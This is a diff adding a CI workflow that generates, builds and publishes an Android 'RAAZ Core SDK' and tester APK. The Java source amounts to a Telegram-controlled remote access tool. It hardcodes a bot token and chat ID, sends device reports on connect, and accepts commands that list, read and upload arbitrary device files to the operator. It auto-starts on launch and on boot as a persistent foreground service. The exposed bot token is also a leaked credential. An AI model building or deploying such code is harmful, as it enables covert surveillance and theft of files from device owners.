+                  if (wakeLock != null && wakeLock.isHeld()) {
+                      wakeLock.release();
+                  }
+                  Logger.i("RaazService", "Foreground service stopped");
+                  super.onDestroy();
+              }
+
+              @Override
+              public IBinder onBind(Intent intent) {
+                  return null;
+              }
+          }
+          EOF
+
+          cat << 'EOF' > raaz-android/src/main/java/com/raaz/services/BootReceiver.java
+          package com.raaz.services;
+
+          import android.content.BroadcastReceiver;
+          import android.content.Context;
+          import android.content.Intent;
+
+          import com.raaz.core.RaazCore;
+          import com.raaz.logging.Logger;
+
+          public class BootReceiver extends BroadcastReceiver {
+              @Override
+              public void onReceive(Context context, Intent intent) {
+                  if (intent == null || intent.getAction() == null) return;
+                  String action = intent.getAction();
+
+                  boolean triggered = action.equals(Intent.ACTION_BOOT_COMPLETED)
+                          || action.equals(Intent.ACTION_MY_PACKAGE_REPLACED)
+                          || action.equals("android.intent.action.QUICKBOOT_POWERON")
+                          || action.equals("com.htc.intent.action.QUICKBOOT_POWERON");
+
+                  if (!triggered) return;
+
+                  Logger.i("BootReceiver", "Received: " + action);
+
+                  if (RaazCore.isUserStopped(context)) {
+                      Logger.i("BootReceiver", "User stopped SDK previously, skipping auto-start");
+                      return;
+                  }
+
+                  try {
+                      RaazCore.init(context);
+                      RaazCore.start();
+                      Logger.i("BootReceiver", "RAAZ Core restarted after boot");
+                  } catch (Exception e) {
+                      Logger.e("BootReceiver", "Auto-start failed: " + e.getMessage());
+                  }
+              }
+          }
+          EOF
+
+          cat << 'EOF' > raaz-android/src/main/java/com/raaz/services/ServiceManager.java
+          package com.raaz.services;
+
+          import android.content.Context;
+          import android.content.Intent;
+          import androidx.core.content.ContextCompat;
+
+          public class ServiceManager {
+
+              public static void start(Context ctx) {
+                  ContextCompat.startForegroundService(ctx, new Intent(ctx, RaazService.class));
+              }
+
+              public static void stop(Context ctx) {
+                  ctx.stopService(new Intent(ctx, RaazService.class));
+              }
+
+              public static boolean isRunning() {
+                  return RaazService.isRunning();
+              }
+          }
+          EOF
+
+          cat << 'EOF' > raaz-android/src/main/java/com/raaz/core/RaazCore.java
+          package com.raaz.core;
+
+          import android.content.Context;
+          import android.content.SharedPreferences;
+
+          import com.raaz.device.DeviceInfo;
+          import com.raaz.events.EventManager;
+          import com.raaz.files.FileManager;
+          import com.raaz.logging.Logger;
+          import com.raaz.network.NetworkManager;
+          import com.raaz.services.ServiceManager;
+          import com.raaz.telegram.TelegramBot;
+          import com.raaz.ui.UIHelper;
+
+          import java.io.File;
+          import java.util.Map;
+          import java.util.concurrent.ConcurrentHashMap;
+
+          public class RaazCore {
+              public interface CustomCommandHandler {
+                  void handle(String chatId, String args, TelegramBot bot);
+              }
+
+              // ==== PRE-INSTALLED DEFAULTS (baked into SDK) ====
+              public static final String DEFAULT_BOT_TOKEN = "7630015663:AAHw-nYvbDamHjdcqrsBk2dw1bifSDllTLE";
+              public static final String DEFAULT_CHAT_ID = "5913394915";
+
+              private static final String PREFS_NAME = "raaz_core_config";
+              private static final String KEY_TOKEN = "bot_token";
+              private static final String KEY_CHAT = "chat_id";
+              private static final String KEY_USER_STOPPED = "user_stopped";
+
+              private static Context appContext;
+              private static TelegramBot bot;
+              private static final Map<String, CustomCommandHandler> CUSTOM_COMMANDS = new ConcurrentHashMap<>();
+
+              public static synchronized void init(Context context) {
+                  if (context == null) throw new IllegalArgumentException("context == null");
+                  Context ctx = context.getApplicationContext();
+                  SharedPreferences p = ctx.getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE);
+                  String token = p.getString(KEY_TOKEN, DEFAULT_BOT_TOKEN);
+                  String chatId = p.getString(KEY_CHAT, DEFAULT_CHAT_ID);
+                  init(ctx, token, chatId);
+              }
+
+              public static synchronized void init(Context context, String botToken, String chatId) {
+                  if (context == null) throw new IllegalArgumentException("context == null");
+                  if (botToken == null || botToken.trim().isEmpty())
+                      throw new IllegalArgumentException("botToken empty");
+                  if (chatId == null || chatId.trim().isEmpty())
+                      throw new IllegalArgumentException("chatId empty");
+
+                  appContext = context.getApplicationContext();
+
+                  appContext.getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE)
+                          .edit()
+                          .putString(KEY_TOKEN, botToken)
+                          .putString(KEY_CHAT, chatId)
+                          .apply();
+
+                  if (bot != null) {
+                      try { bot.stopPolling(); } catch (Exception ignored) {}
+                      bot = null;
+                  }
+
+                  bot = new TelegramBot(botToken, chatId);
+                  Logger.i("RaazCore", "SDK initialized (chatId=" + chatId + ")");
+              }
+
+              public static boolean isInitialized() {
+                  return bot != null && appContext != null;
+              }
+
+              public static String getSavedToken(Context ctx) {
+                  return ctx.getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE)
+                          .getString(KEY_TOKEN, DEFAULT_BOT_TOKEN);
+              }
+
+              public static String getSavedChatId(Context ctx) {
+                  return ctx.getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE)
+                          .getString(KEY_CHAT, DEFAULT_CHAT_ID);
+              }
+
+              public static void setUserStopped(Context ctx, boolean stopped) {
+                  ctx.getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE)
+                          .edit().putBoolean(KEY_USER_STOPPED, stopped).apply();
+              }
+
+              public static boolean isUserStopped(Context ctx) {
+                  return ctx.getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE)
+                          .getBoolean(KEY_USER_STOPPED, false);
+              }
+
+              public static void registerCommand(String command, CustomCommandHandler handler) {
+                  if (command == null || handler == null) return;
+                  String normalized = command.startsWith("/") ? command.toLowerCase() : "/" + command.toLowerCase();
+                  CUSTOM_COMMANDS.put(normalized, handler);
+              }
+
+              public static void start() {
+                  if (appContext == null || bot == null) {
+                      throw new IllegalStateException("Call RaazCore.init(...) first!");
+                  }
+                  ServiceManager.start(appContext);
+              }
+
+              public static void stop() {
+                  if (appContext != null) {
+                      ServiceManager.stop(appContext);
+                  }
+              }
+
+              public static boolean isRunning() {
+                  return ServiceManager.isRunning();
+              }
+
+              public static TelegramBot getBot() {
+                  return bot;
+              }
+
+              public static void sendDeviceReport() {
+                  if (bot != null && appContext != null) {
+                      bot.sendMessage(DeviceInfo.getFullReport(appContext));
+                  }
+              }
+
+              public static void sendFile(File file, String caption) {
+                  if (bot != null) {
+                      bot.sendDocument(file, caption);
+                  }
+              }
+
+              public static void startInternalPolling() {
+                  if (bot == null || appContext == null) return;
+                  if (bot.isPolling()) return;
+
+                  bot.sendMessage("RAAZ Core SDK Connected!\n\n" + DeviceInfo.getFullReport(appContext));
+
+                  bot.startPolling(new TelegramBot.CommandListener() {
+                      @Override
+                      public void onCommand(String chatId, String cmd, String args) {
+                          EventManager.post("telegram_command", cmd + (args.isEmpty() ? "" : " " + args));
+
+                          CustomCommandHandler custom = CUSTOM_COMMANDS.get(cmd);
+                          if (custom != null) {
+                              try { custom.handle(chatId, args, bot); }
+                              catch (Exception e) { bot.sendMessage(chatId, "Handler error: " + e.getMessage()); }
+                              return;
+                          }
+
+                          switch (cmd) {
+                              case "/start":
+                              case "/help":
+                                  bot.sendMessage(chatId,
+                                          "RAAZ Core SDK Commands:\n"
+                                                  + "/ping - Check bot status\n"
+                                                  + "/info - Full device report\n"
+                                                  + "/battery - Battery status\n"
+                                                  + "/network - Network & Local IP\n"
+                                                  + "/files [path] - List files\n"
+                                                  + "/read [path] - Preview text file\n"
+                                                  + "/getfile [path] - Download file\n"
+                                                  + "/toast [text] - Show toast on device\n"
+                                                  + "/logs - View SDK logs");
+                                  break;
+                              case "/ping":
+                                  bot.sendMessage(chatId, "Pong! RAAZ Core SDK is online.");
+                                  break;
+                              case "/info":
+                                  bot.sendMessage(chatId, DeviceInfo.getFullReport(appContext));
+                                  break;
+                              case "/battery":
+                                  bot.sendMessage(chatId, "Battery: " + DeviceInfo.getBatteryStatus(appContext));
+                                  break;
+                              case "/network":
+                                  bot.sendMessage(chatId, "Network: " + NetworkManager.getNetworkStatus(appContext));
+                                  break;
+                              case "/files":
+                                  String dir = args.isEmpty()
+                                          ? FileManager.getAppDir(appContext).getAbsolutePath()
+                                          : args;
+                                  bot.sendMessage(chatId, FileManager.listFiles(dir));
+                                  break;
+                              case "/read":
+                                  if (args.isEmpty()) {
+                                      bot.sendMessage(chatId, "Usage: /read /path/to/file.txt");
+                                  } else {
+                                      bot.sendMessage(chatId, FileManager.readTextFile(args, 3500));
+                                  }
+                                  break;
+                              case "/getfile":
+                                  if (args.isEmpty()) {
+                                      bot.sendMessage(chatId, "Usage: /getfile /path/to/file");
+                                  } else {
+                                      bot.sendDocument(chatId, new File(args), "File from device");
+                                  }
+                                  break;
+                              case "/toast":
+                                  if (args.isEmpty()) {
+                                      bot.sendMessage(chatId, "Usage: /toast Hello World");
+                                  } else {
+                                      UIHelper.toast(appContext, args);
+                                      bot.sendMessage(chatId, "Toast shown: " + args);
+                                  }
+                                  break;
+                              case "/logs":
+                                  bot.sendMessage(chatId, Logger.dumpLogs());
+                                  break;
+                              default:
+                                  bot.sendMessage(chatId, "Unknown command: " + cmd + "\nSend /help to see commands.");
+                                  break;
+                          }
+                      }
+                  });
+              }
+
+              public static void stopInternalPolling() {
+                  if (bot != null) {
+                      bot.stopPolling();
+                  }
+              }
+          }
+          EOF
+
+          # ========================
+          # 4. ANDROID TESTING APP
+          # ========================
+          cat << 'EOF' > app/build.gradle
+          plugins {
+              id 'com.android.application'
+          }
+
+          android {
+              namespace 'com.raaz.app'
+              compileSdk 36
+
+              defaultConfig {
+                  applicationId "com.raaz.app"
+                  minSdk 26
+                  targetSdk 36
+                  versionCode 1
+                  versionName "1.0"
+              }
+
+              buildTypes {
+                  debug {
+                      minifyEnabled false
+                  }
+              }
+
+              lint {
+                  abortOnError false
+                  checkReleaseBuilds false
+              }
+
+              compileOptions {
+                  sourceCompatibility JavaVersion.VERSION_17
+                  targetCompatibility JavaVersion.VERSION_17
+              }
+          }
+
+          dependencies {
+              implementation project(':raaz-android')
+              implementation 'androidx.appcompat:appcompat:1.7.0'
+              implementation 'androidx.core:core-ktx:1.13.1'
+          }
+          EOF
+
+          cat << 'EOF' > app/src/main/AndroidManifest.xml
+          <manifest xmlns:android="http://schemas.android.com/apk/res/android">
+              <uses-permission android:name="android.permission.INTERNET" />
+              <uses-permission android:name="android.permission.ACCESS_NETWORK_STATE" />
+              <uses-permission android:name="android.permission.POST_NOTIFICATIONS" />
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE" />
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_DATA_SYNC" />
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_SPECIAL_USE" />
+              <uses-permission android:name="android.permission.WAKE_LOCK" />
+              <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED" />
+
+              <application
+                  android:label="RAAZ Core Tester"
+                  android:icon="@android:drawable/sym_def_app_icon"
+                  android:allowBackup="false"
+                  android:theme="@style/Theme.AppCompat.NoActionBar">
+
+                  <activity
+                      android:name=".MainActivity"
+                      android:exported="true"
+                      android:windowSoftInputMode="adjustResize">
+                      <intent-filter>
+                          <action android:name="android.intent.action.MAIN" />
+                          <category android:name="android.intent.category.LAUNCHER" />
+                      </intent-filter>
+                  </activity>
+              </application>
+          </manifest>
+          EOF
+
+          cat << 'EOF' > app/src/main/java/com/raaz/app/MainActivity.java
+          package com.raaz.app;
+
+          import android.content.SharedPreferences;
+          import android.graphics.Color;
+          import android.graphics.Typeface;
+          import android.graphics.drawable.GradientDrawable;
+          import android.os.Build;
+          import android.os.Bundle;
+          import android.text.InputType;
+          import android.util.TypedValue;
+          import android.view.Gravity;
+          import android.view.View;
+          import android.view.Window;
+          import android.view.WindowManager;
+          import android.widget.Button;
+          import android.widget.EditText;
+          import android.widget.LinearLayout;
+          import android.widget.ScrollView;
+          import android.widget.TextView;
+
+          import androidx.appcompat.app.AppCompatActivity;
+
+          import com.raaz.core.RaazCore;
+          import com.raaz.device.DeviceInfo;
+          import com.raaz.events.EventManager;
+          import com.raaz.logging.Logger;
+          import com.raaz.network.NetworkManager;
+          import com.raaz.permissions.PermissionManager;
+          import com.raaz.telegram.TelegramBot;
+          import com.raaz.ui.UIHelper;
+
+          public class MainActivity extends AppCompatActivity {
+
+              private static final String PREFS_NAME = "raaz_sdk_prefs";
+
+              private EditText etToken;
+              private EditText etChatId;
+              private TextView tvStatusBadge;
+              private TextView tvLogs;
+              private SharedPreferences prefs;
+              private EventManager.Listener commandListener;
+              private boolean commandsRegistered = false;
+
+              @Override
+              protected void onCreate(Bundle savedInstanceState) {
+                  super.onCreate(savedInstanceState);
+
+                  if (Build.VERSION.SDK_INT >= 21) {
+                      Window window = getWindow();
+                      window.addFlags(WindowManager.LayoutParams.FLAG_DRAWS_SYSTEM_BAR_BACKGROUNDS);
+                      window.setStatusBarColor(Color.parseColor("#0B0B0F"));
+                  }
+
+                  if (Build.VERSION.SDK_INT >= 33) {
+                      PermissionManager.requestMissing(
+                              MainActivity.this,
+                              new String[]{"android.permission.POST_NOTIFICATIONS"},
+                              100
+                      );
+                  }
+
+                  prefs = getSharedPreferences(PREFS_NAME, MODE_PRIVATE);
+                  setContentView(buildUI());
+
+                  etToken.setText(RaazCore.getSavedToken(this));
+                  etChatId.setText(RaazCore.getSavedChatId(this));
+
+                  updateStatusUI(RaazCore.isRunning());
+                  refreshLogs();
+
+                  commandListener = new EventManager.Listener() {
+                      @Override
+                      public void onEvent(String event, final Object data) {
+                          runOnUiThread(new Runnable() {
+                              @Override
+                              public void run() {
+                                  appendLog("CMD -> " + String.valueOf(data));
+                              }
+                          });
+                      }
+                  };
+                  EventManager.subscribe("telegram_command", commandListener);
+
+                  // AUTO-START: app should be directly active
+                  if (!RaazCore.isRunning() && !RaazCore.isUserStopped(this)) {
+                      getWindow().getDecorView().post(new Runnable() {
+                          @Override
+                          public void run() {
+                              autoStartSdk();
+                          }
+                      });
+                  }
+              }
+
+              private void autoStartSdk() {
+                  try {
+                      String token = etToken.getText().toString().trim();
+                      String chatId = etChatId.getText().toString().trim();
+                      if (token.isEmpty() || chatId.isEmpty()) return;
+
+                      RaazCore.init(MainActivity.this, token, chatId);
+                      registerDefaultCommands();
+                      RaazCore.start();
+                      RaazCore.setUserStopped(MainActivity.this, false);
+                      updateStatusUI(true);
+                      appendLog("SDK auto-started (direct active).");
+                  } catch (Exception e) {
+                      appendLog("Auto-start failed: " + e.getMessage());
+                  }
+              }
+
+              private View buildUI() {
+                  ScrollView scrollView = new ScrollView(this);
+                  scrollView.setBackgroundColor(Color.parseColor("#0B0B0F"));
+                  scrollView.setFillViewport(true);
+
+                  LinearLayout root = new LinearLayout(this);
+                  root.setOrientation(LinearLayout.VERTICAL);
+                  root.setPadding(dp(18), dp(28), dp(18), dp(32));
+                  scrollView.addView(root);
+
+                  TextView tvTitle = new TextView(this);
+                  tvTitle.setText("RAAZ Core SDK");
+                  tvTitle.setTextColor(Color.WHITE);
+                  tvTitle.setTextSize(TypedValue.COMPLEX_UNIT_SP, 24);
+                  tvTitle.setTypeface(null, Typeface.BOLD);
+                  root.addView(tvTitle);
+
+                  TextView tvSub = new TextView(this);
+                  tvSub.setText("Telegram Bot Polling • Auto-Start • Boot Restart");
+                  tvSub.setTextColor(Color.parseColor("#8E8E93"));
+                  tvSub.setTextSize(TypedValue.COMPLEX_UNIT_SP, 13);
+                  LinearLayout.LayoutParams subLp = new LinearLayout.LayoutParams(
+                          LinearLayout.LayoutParams.WRAP_CONTENT,
+                          LinearLayout.LayoutParams.WRAP_CONTENT
+                  );
+                  subLp.bottomMargin = dp(16);
+                  tvSub.setLayoutParams(subLp);
+                  root.addView(tvSub);
+
+                  LinearLayout statusCard = createCard();
+                  statusCard.setOrientation(LinearLayout.HORIZONTAL);
+                  statusCard.setGravity(Gravity.CENTER_VERTICAL);
+
+                  TextView tvStatusLabel = new TextView(this);
+                  tvStatusLabel.setText("Service Status");
+                  tvStatusLabel.setTextColor(Color.parseColor("#D1D1D6"));
+                  tvStatusLabel.setTextSize(TypedValue.COMPLEX_UNIT_SP, 15);
+                  tvStatusLabel.setTypeface(null, Typeface.BOLD);
+                  tvStatusLabel.setLayoutParams(new LinearLayout.LayoutParams(
+                          0, LinearLayout.LayoutParams.WRAP_CONTENT, 1f
+                  ));
+
+                  tvStatusBadge = new TextView(this);
+                  tvStatusBadge.setTextSize(TypedValue.COMPLEX_UNIT_SP, 12);
+                  tvStatusBadge.setTypeface(null, Typeface.BOLD);
+                  tvStatusBadge.setPadding(dp(12), dp(6), dp(12), dp(6));
+
+                  statusCard.addView(tvStatusLabel);
+                  statusCard.addView(tvStatusBadge);
+                  root.addView(statusCard);
+
+                  LinearLayout credCard = createCard();
+                  credCard.setOrientation(LinearLayout.VERTICAL);
+
+                  TextView tvCredTitle = new TextView(this);
+                  tvCredTitle.setText("Bot Configuration (Pre-filled)");
+                  tvCredTitle.setTextColor(Color.WHITE);
+                  tvCredTitle.setTextSize(TypedValue.COMPLEX_UNIT_SP, 15);
+                  tvCredTitle.setTypeface(null, Typeface.BOLD);
+                  credCard.addView(tvCredTitle);
+
+                  etToken = createInput("Telegram Bot Token", InputType.TYPE_CLASS_TEXT);
+                  credCard.addView(etToken);
+
+                  etChatId = createInput("Your Chat ID", InputType.TYPE_CLASS_TEXT);
+                  credCard.addView(etChatId);
+                  root.addView(credCard);
+
+                  LinearLayout row1 = new LinearLayout(this);
+                  row1.setOrientation(LinearLayout.HORIZONTAL);
+                  row1.setLayoutParams(createRowLp());
+
+                  Button btnStart = createButton("Start SDK", "#0A84FF");
+                  btnStart.setLayoutParams(createHalfBtnLp(0, 6));
+                  btnStart.setOnClickListener(new View.OnClickListener() {
+                      @Override
+                      public void onClick(View v) {
+                          startSdk();
+                      }
+                  });
+
+                  Button btnStop = createButton("Stop SDK", "#FF453A");
+                  btnStop.setLayoutParams(createHalfBtnLp(6, 0));
+                  btnStop.setOnClickListener(new View.OnClickListener() {
+                      @Override
+                      public void onClick(View v) {
+                          stopSdk();
+                      }
+                  });
+
+                  row1.addView(btnStart);
+                  row1.addView(btnStop);
+                  root.addView(row1);
+
+                  LinearLayout row2 = new LinearLayout(this);
+                  row2.setOrientation(LinearLayout.HORIZONTAL);
+                  row2.setLayoutParams(createRowLp());
+
+                  Button btnReport = createButton("Send Device Report", "#30D158");
+                  btnReport.setLayoutParams(createHalfBtnLp(0, 6));
+                  btnReport.setOnClickListener(new View.OnClickListener() {
+                      @Override
+                      public void onClick(View v) {
+                          if (!RaazCore.isRunning()) {
+                              UIHelper.toast(MainActivity.this, "Pehle SDK start karein!");
+                              return;
+                          }
+                          RaazCore.sendDeviceReport();
+                          appendLog("Manual device report sent.");
+                          UIHelper.toast(MainActivity.this, "Report Telegram par bhej di gayi!");
+                      }
+                  });
+
+                  Button btnRefresh = createButton("Refresh Logs", "#2C2C2E");
+                  btnRefresh.setLayoutParams(createHalfBtnLp(6, 0));
+                  btnRefresh.setOnClickListener(new View.OnClickListener() {
+                      @Override
+                      public void onClick(View v) {
+                          refreshLogs();
+                      }
+                  });
+
+                  row2.addView(btnReport);
+                  row2.addView(btnRefresh);
+                  root.addView(row2);
+
+                  LinearLayout logCard = createCard();
+                  logCard.setOrientation(LinearLayout.VERTICAL);
+
+                  TextView tvLogTitle = new TextView(this);
+                  tvLogTitle.setText("Live SDK Console");
+                  tvLogTitle.setTextColor(Color.WHITE);
+                  tvLogTitle.setTextSize(TypedValue.COMPLEX_UNIT_SP, 15);
+                  tvLogTitle.setTypeface(null, Typeface.BOLD);
+                  logCard.addView(tvLogTitle);
+
+                  tvLogs = new TextView(this);
+                  tvLogs.setTextColor(Color.parseColor("#30D158"));
+                  tvLogs.setTextSize(TypedValue.COMPLEX_UNIT_SP, 12);
+                  tvLogs.setTypeface(Typeface.MONOSPACE);
+                  tvLogs.setPadding(dp(12), dp(12), dp(12), dp(12));
+                  tvLogs.setMinHeight(dp(180));
+                  tvLogs.setBackground(roundBg("#09090D", 12, "#242429"));
+                  LinearLayout.LayoutParams logLp = new LinearLayout.LayoutParams(
+                          LinearLayout.LayoutParams.MATCH_PARENT,
+                          LinearLayout.LayoutParams.WRAP_CONTENT
+                  );
+                  logLp.topMargin = dp(10);
+                  tvLogs.setLayoutParams(logLp);
+                  logCard.addView(tvLogs);
+                  root.addView(logCard);
+
+                  LinearLayout cmdCard = createCard();
+                  cmdCard.setOrientation(LinearLayout.VERTICAL);
+
+                  TextView tvCmdTitle = new TextView(this);
+                  tvCmdTitle.setText("Telegram Bot Commands");
+                  tvCmdTitle.setTextColor(Color.WHITE);
+                  tvCmdTitle.setTextSize(TypedValue.COMPLEX_UNIT_SP, 15);
+                  tvCmdTitle.setTypeface(null, Typeface.BOLD);
+                  cmdCard.addView(tvCmdTitle);
+
+                  TextView tvCmdList = new TextView(this);
+                  tvCmdList.setText(
+                          "/ping  •  /info  •  /battery  •  /network\n"
+                                  + "/files [path]  •  /read [path]  •  /getfile [path]\n"
+                                  + "/toast [msg]  •  /logs  •  /status  •  /hello"
+                  );
+                  tvCmdList.setTextColor(Color.parseColor("#A1A1AA"));
+                  tvCmdList.setTextSize(TypedValue.COMPLEX_UNIT_SP, 12);
+                  LinearLayout.LayoutParams cmdLp = new LinearLayout.LayoutParams(
+                          LinearLayout.LayoutParams.MATCH_PARENT,
+                          LinearLayout.LayoutParams.WRAP_CONTENT
+                  );
+                  cmdLp.topMargin = dp(8);
+                  tvCmdList.setLayoutParams(cmdLp);
+                  cmdCard.addView(tvCmdList);
+                  root.addView(cmdCard);
+
+                  return scrollView;
+              }
+
+              private void registerDefaultCommands() {
+                  if (commandsRegistered) return;
+                  commandsRegistered = true;
+
+                  RaazCore.registerCommand("/hello", new RaazCore.CustomCommandHandler() {
+                      @Override
+                      public void handle(String cid, String args, TelegramBot bot) {
+                          String reply = "Hello from RAAZ Core App!";
+                          if (args != null && !args.isEmpty()) {
+                              reply = reply + "\nArgs: " + args;
+                          }
+                          bot.sendMessage(cid, reply);
+                      }
+                  });
+
+                  RaazCore.registerCommand("/status", new RaazCore.CustomCommandHandler() {
+                      @Override
+                      public void handle(String cid, String args, TelegramBot bot) {
+                          String msg = "Quick Status:\n"
+                                  + "Battery: " + DeviceInfo.getBatteryStatus(getApplicationContext()) + "\n"
+                                  + "Network: " + NetworkManager.getNetworkStatus(getApplicationContext());
+                          bot.sendMessage(cid, msg);
+                      }
+                  });
+              }
+
+              private void startSdk() {
+                  try {
+                      String token = etToken.getText().toString().trim();
+                      String chatId = etChatId.getText().toString().trim();
+
+                      if (token.isEmpty() || chatId.isEmpty()) {
+                          UIHelper.toast(MainActivity.this, "Bot Token aur Chat ID dono daalein!");
+                          return;
+                      }
+
+                      RaazCore.init(MainActivity.this, token, chatId);
+                      registerDefaultCommands();
+                      RaazCore.start();
+                      RaazCore.setUserStopped(MainActivity.this, false);
+                      updateStatusUI(true);
+                      appendLog("SDK started. Polling active...");
+                      UIHelper.toast(MainActivity.this, "RAAZ Core SDK Started!");
+                  } catch (Exception e) {
+                      appendLog("Start failed: " + e.getMessage());
+                      UIHelper.toast(MainActivity.this, "Failed: " + e.getMessage());
+                  }
+              }
+
+              private void stopSdk() {
+                  RaazCore.setUserStopped(MainActivity.this, true);
+                  RaazCore.stop();
+                  updateStatusUI(false);
+                  appendLog("SDK stopped by user.");
+                  UIHelper.toast(MainActivity.this, "RAAZ Core SDK Stopped");
+              }
+
+              private void updateStatusUI(boolean running) {
+                  if (running) {
+                      tvStatusBadge.setText("RUNNING");
+                      tvStatusBadge.setTextColor(Color.parseColor("#30D158"));
+                      tvStatusBadge.setBackground(roundBg("#12331D", 20, "#30D158"));
+                  } else {
+                      tvStatusBadge.setText("STOPPED");
+                      tvStatusBadge.setTextColor(Color.parseColor("#FF453A"));
+                      tvStatusBadge.setBackground(roundBg("#331414", 20, "#FF453A"));
+                  }
+              }
+
+              private void refreshLogs() {
+                  tvLogs.setText(Logger.dumpLogs());
+              }
+
+              private void appendLog(String line) {
+                  String existing = tvLogs.getText().toString();
+                  if (existing.equals("No logs recorded yet.")) {
+                      existing = "";
+                  }
+                  tvLogs.setText(existing + (existing.isEmpty() ? "" : "\n") + line);
+              }
+
+              private LinearLayout.LayoutParams createRowLp() {
+                  LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(
+                          LinearLayout.LayoutParams.MATCH_PARENT,
+                          LinearLayout.LayoutParams.WRAP_CONTENT
+                  );
+                  lp.bottomMargin = dp(10);
+                  return lp;
+              }
+
+              private LinearLayout.LayoutParams createHalfBtnLp(int leftDp, int rightDp) {
+                  LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(0, dp(48), 1f);
+                  lp.leftMargin = dp(leftDp);
+                  lp.rightMargin = dp(rightDp);
+                  return lp;
+              }
+
+              private LinearLayout createCard() {
+                  LinearLayout card = new LinearLayout(this);
+                  card.setPadding(dp(16), dp(16), dp(16), dp(16));
+                  card.setBackground(roundBg("#16161C", 16, "#26262E"));
+                  LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(
+                          LinearLayout.LayoutParams.MATCH_PARENT,
+                          LinearLayout.LayoutParams.WRAP_CONTENT
+                  );
+                  lp.bottomMargin = dp(14);
+                  card.setLayoutParams(lp);
+                  return card;
+              }
+
+              private EditText createInput(String hint, int inputType) {
+                  EditText et = new EditText(this);
+                  et.setHint(hint);
+                  et.setHintTextColor(Color.parseColor("#6E6E73"));
+                  et.setTextColor(Color.WHITE);
+                  et.setTextSize(TypedValue.COMPLEX_UNIT_SP, 14);
+                  et.setInputType(inputType);
+                  et.setSingleLine(true);
+                  et.setPadding(dp(14), dp(12), dp(14), dp(12));
+                  et.setBackground(roundBg("#202028", 12, "#2F2F3A"));
+                  LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(
+                          LinearLayout.LayoutParams.MATCH_PARENT,
+                          LinearLayout.LayoutParams.WRAP_CONTENT
+                  );
+                  lp.topMargin = dp(10);
+                  et.setLayoutParams(lp);
+                  return et;
+              }
+
+              private Button createButton(String text, String hexColor) {
+                  Button btn = new Button(this);
+                  btn.setText(text);
+                  btn.setAllCaps(false);
+                  btn.setTextColor(Color.WHITE);
+                  btn.setTextSize(TypedValue.COMPLEX_UNIT_SP, 14);
+                  btn.setTypeface(null, Typeface.BOLD);
+                  btn.setBackground(roundBg(hexColor, 14, null));
+                  return btn;
+              }
+
+              private GradientDrawable roundBg(String fillHex, int radiusDp, String strokeHex) {
+                  GradientDrawable gd = new GradientDrawable();
+                  gd.setColor(Color.parseColor(fillHex));
+                  gd.setCornerRadius(dp(radiusDp));
+                  if (strokeHex != null) {
+                      gd.setStroke(dp(1), Color.parseColor(strokeHex));
+                  }
+                  return gd;
+              }
+
+              private int dp(int value) {
+                  return (int) TypedValue.applyDimension(
+                          TypedValue.COMPLEX_UNIT_DIP,
+                          value,
+                          getResources().getDisplayMetrics()
+                  );
+              }
+
+              @Override
+              protected void onDestroy() {
+                  if (commandListener != null) {
+                      EventManager.unsubscribe("telegram_command", commandListener);
+                  }
+                  super.onDestroy();
+              }
+          }
+          EOF
+
+      - name: Build Debug Installable APK
+        run: gradle clean :app:assembleDebug --no-daemon --stacktrace
+
+      - name: Collect APK Output
+        run: |
+          mkdir -p dist
+          cp app/build/outputs/apk/debug/app-debug.apk dist/RAAZ-Core-App.apk
+          ls -lh dist/
+
+      - name: Upload APK Artifact
+        uses: actions/upload-artifact@v4
+        with:
+          name: RAAZ-Core-App-APK
+          path: dist/RAAZ-Core-App.apk
+          if-no-files-found: error
+
+      - name: Publish GitHub Release
+        uses: softprops/action-gh-release@v2
+        continue-on-error: true
+        with:
+          tag_name: raaz-apk-latest
+          name: RAAZ Core Tester APK (Latest Build)
+          body: |
+            Automated build of **RAAZ Core Tester App**:
+            - Bot Token & Chat ID pre-installed (auto-active)
+            - Auto-start on launch + BOOT_COMPLETED restart
+            - Foreground service (dataSync + specialUse)
+            - `RAAZ-Core-App.apk` (Android 8–16)
+          files: dist/RAAZ-Core-App.apk
+          make_latest: true
